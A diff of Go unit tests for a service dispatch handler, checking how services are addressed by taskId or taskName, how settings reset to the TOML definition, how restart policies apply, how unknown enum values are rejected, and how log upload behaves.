 		existing := &model.Task{Name: "heartbeat", Kind: model.KindService, ManualTrigger: true}
 		h := newDispatchHandler(shellAvailable(), map[string]*model.Task{"heartbeat": existing})
 		runner := h.taskManager.(*fakeTaskRunner)
-		err := h.HandleServiceControl(protocol.ServiceControl{TaskID: "heartbeat", Action: protocol.ServiceActionStart})
+		err := h.HandleServiceControl(protocol.ServiceControl{TaskName: "heartbeat", Action: protocol.ServiceActionStart})
 		require.NoError(t, err)
 		assert.Equal(t, []string{"heartbeat"}, runner.startedServices)
 	})
 
-	t.Run("ULID of a station-declared service", func(t *testing.T) {
+	t.Run("taskId of a station-declared service", func(t *testing.T) {
 		h := newDispatchHandler(shellAvailable(), nil)
 		runner := h.taskManager.(*fakeTaskRunner)
 		err := h.HandleServiceControl(protocol.ServiceControl{TaskID: "svc-1", Action: protocol.ServiceActionStart})
 		require.NoError(t, err)
 		assert.Equal(t, []string{"station-svc-1"}, runner.startedServices)
 	})
+}
+
+// Each apply starts from the TOML definition, so an override the station
+// stops sending (reset) gives the TOML's command and env back.
+func TestHandleServiceApply_MergeResetsToTOML(t *testing.T) {
+	toml := &model.Task{
+		Name:          "heartbeat",
+		Kind:          model.KindService,
+		ManualTrigger: true,
+		Restart:       model.RestartAlways,
+		Instances:     1,
+		MaxConcurrent: 1,
+		Env:           map[string]string{"A": "1"},
+		ExecutionDef:  &model.ShellExecution{Script: "heartbeat.sh"},
+	}
+	live := *toml
+	h := newDispatchHandler(shellAvailable(), map[string]*model.Task{"heartbeat": &live})
+	h.localTasks = runtime.NewTaskRegistry(map[string]*model.Task{"heartbeat": toml})
+	runner := h.taskManager.(*fakeTaskRunner)
+
+	require.NoError(t, h.HandleServiceApply(protocol.ServiceApply{
+		LogUpload: protocol.LogUploadNone,
+		TaskName:  "heartbeat", Spec: shellScript(t, "override.sh"),
+		Settings: &protocol.ServiceSettings{Instances: 2},
+		State:    protocol.DesiredStateStopped,
+	}))
+	require.NoError(t, h.HandleServiceApply(protocol.ServiceApply{LogUpload: protocol.LogUploadNone, TaskName: "heartbeat", State: protocol.DesiredStateStopped}))
+	require.Len(t, runner.upserted, 2)
+	got := runner.upserted[1]
+	assert.Same(t, toml.ExecutionDef, got.ExecutionDef)
+	assert.Equal(t, 1, got.Instances)
+	assert.Equal(t, map[string]string{"A": "1"}, got.Env)
+}
+
+// restartPolicy sets when the instances restart; absent keeps the TOML's
+// (always for a station-declared service).
+func TestHandleServiceApply_RestartPolicy(t *testing.T) {
+	toml := &model.Task{Name: "web", Kind: model.KindService, ManualTrigger: true, Restart: model.RestartOnFailure, Instances: 1, ExecutionDef: &model.ShellExecution{Script: "serve"}}
+	h := newDispatchHandler(shellAvailable(), map[string]*model.Task{"web": toml})
+	h.localTasks = runtime.NewTaskRegistry(map[string]*model.Task{"web": toml})
+	runner := h.taskManager.(*fakeTaskRunner)
+	apply := func(svc protocol.ServiceApply) model.RestartPolicy {
+		t.Helper()
+		svc.LogUpload, svc.State, svc.Settings = protocol.LogUploadNone, protocol.DesiredStateStopped, &protocol.ServiceSettings{}
+		require.NoError(t, h.HandleServiceApply(svc))
+		return runner.upserted[len(runner.upserted)-1].Restart
+	}
+
+	assert.Equal(t, model.RestartNever, apply(protocol.ServiceApply{TaskName: "web", RestartPolicy: protocol.RestartPolicyNever}))
+	assert.Equal(t, model.RestartOnFailure, apply(protocol.ServiceApply{TaskName: "web"}), "absent goes back to the TOML's")
+	declared := protocol.ServiceApply{TaskID: "svc-1", Spec: shellScript(t, "serve")}
+	assert.Equal(t, model.RestartAlways, apply(declared))
+	declared.RestartPolicy = protocol.RestartPolicyOnFailure
+	assert.Equal(t, model.RestartOnFailure, apply(declared))
+}
+
+func TestHandleServiceApply_RejectsUnknownEnums(t *testing.T) {
+	h := newDispatchHandler(executor.Availability{Shell: executor.BackendStatus{Available: true}}, nil)
+	for name, svc := range map[string]protocol.ServiceApply{
+		"backoff": {Settings: &protocol.ServiceSettings{RestartBackoff: "fibonacci"}, State: protocol.DesiredStateRunning},
+		"restart": {RestartPolicy: "sometimes", State: protocol.DesiredStateRunning},
+		"state":   {State: "paused"},
+	} {
+		svc.TaskID, svc.Spec, svc.LogUpload = "01HZX5Z8Q8YB6T2W6Z8Q8YB6T2", shellScript(t, "serve"), protocol.LogUploadNone
+		se, ok := errors.AsType[*StationError](h.HandleServiceApply(svc))
+		require.True(t, ok, name)
+		assert.Equal(t, protocol.ErrorCodeUnsupported, se.Code, name)
+	}
+}
+
+// A service message names its service by exactly one of taskId and taskName,
+// and neither can reach a task of the other kind.
+func TestServiceTarget(t *testing.T) {
+	toml := &model.Task{Name: "web", Kind: model.KindService, ManualTrigger: true}
+	squatter := &model.Task{Name: "station-01J", Kind: model.KindService, ManualTrigger: true}
+	declared := &model.Task{Name: "station-01K", Kind: model.KindService, ManualTrigger: true, StationTaskID: "01K"}
+	h := newDispatchHandler(shellAvailable(), map[string]*model.Task{"web": toml, squatter.Name: squatter, declared.Name: declared})
+
+	for name, c := range map[string]struct {
+		id, local string
+		code      protocol.ErrorCode
+	}{
+		"neither":                       {code: protocol.ErrorCodeInvalid},
+		"both":                          {id: "01K", local: "web", code: protocol.ErrorCodeInvalid},
+		"unknown taskName":              {local: "api", code: protocol.ErrorCodeNotFound},
+		"taskName of a declared one":    {local: "station-01K", code: protocol.ErrorCodeNotFound},
+		"taskId over a local station-*": {id: "01J", code: protocol.ErrorCodeConflict},
+	} {
+		err := h.HandleServiceControl(protocol.ServiceControl{TaskID: c.id, TaskName: c.local, Action: protocol.ServiceActionStart})
+		se, ok := errors.AsType[*StationError](err)
+		require.True(t, ok, name)
+		assert.Equal(t, c.code, se.Code, name)
+	}
+	require.NoError(t, h.HandleServiceControl(protocol.ServiceControl{TaskID: "01K", Action: protocol.ServiceActionStart}))
+	require.NoError(t, h.HandleServiceControl(protocol.ServiceControl{TaskName: "web", Action: protocol.ServiceActionStart}))
+}
+
+// logUpload is required on every apply, is refused when unknown, and is what
+// the service's runs will follow until the next apply.
+func TestHandleServiceApply_LogUpload(t *testing.T) {
+	h := newDispatchHandler(shellAvailable(), nil)
+	runner := h.taskManager.(*fakeTaskRunner)
+	svc := protocol.ServiceApply{TaskID: "svc-1", Spec: shellScript(t, "serve"), State: protocol.DesiredStateRunning}
+
+	se, ok := errors.AsType[*StationError](h.HandleServiceApply(svc))
+	require.True(t, ok)
+	assert.Equal(t, protocol.ErrorCodeInvalid, se.Code)
+
+	svc.LogUpload = "sometimes"
+	se, ok = errors.AsType[*StationError](h.HandleServiceApply(svc))
+	require.True(t, ok)
+	assert.Equal(t, protocol.ErrorCodeUnsupported, se.Code)
+	assert.Empty(t, runner.upserted)
+
+	svc.LogUpload = protocol.LogUploadNone
+	require.NoError(t, h.HandleServiceApply(svc))
+	name := runner.upserted[0].Name
+	assert.Equal(t, protocol.LogUploadNone, h.serviceLogUploadFor(name))
+
+	svc.LogUpload = protocol.LogUploadArchive
+	require.NoError(t, h.HandleServiceApply(svc))
+	assert.Equal(t, protocol.LogUploadArchive, h.serviceLogUploadFor(name))
+
+	require.NoError(t, h.HandleServiceRemove(protocol.ServiceRemove{TaskID: "svc-1"}))
+	assert.Equal(t, protocol.LogUploadNone, h.serviceLogUploadFor(name), "a removed service's last run uploads nothing")
 }
